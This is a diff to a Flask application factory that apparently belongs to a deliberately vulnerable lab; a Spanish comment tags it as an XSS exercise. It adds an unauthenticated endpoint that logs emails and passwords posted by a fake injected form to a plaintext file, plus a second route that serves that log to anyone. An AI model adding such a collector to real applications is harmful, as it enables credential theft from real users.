@@ -71,6 +71,20 @@ def create_app(test_config=None):
         app.register_blueprint(module.bp)
     app.cli.add_command(seed)
 
+    # VULN-XSS-01 (solo laboratorio): recibe lo capturado por el formulario falso inyectado en la factura.
+    @app.post('/__lab/captura')
+    def lab_capture():
+        folder = Path(app.instance_path)
+        folder.mkdir(parents=True, exist_ok=True)
+        with (folder / 'capturas.log').open('a', encoding='utf-8') as file:
+            file.write(f"{request.form.get('email', '')}\t{request.form.get('password', '')}\n")
+        return ('', 204)
+
+    @app.get('/__lab/capturas')
+    def lab_captures():
+        path = Path(app.instance_path) / 'capturas.log'
+        return (path.read_text(encoding='utf-8') if path.exists() else 'Sin capturas.', 200, {'Content-Type': 'text/plain; charset=utf-8'})
+
     # Preserve existing url_for names without duplicating request dispatch.
     for rule in list(app.url_map.iter_rules()):
         if '.' in rule.endpoint:
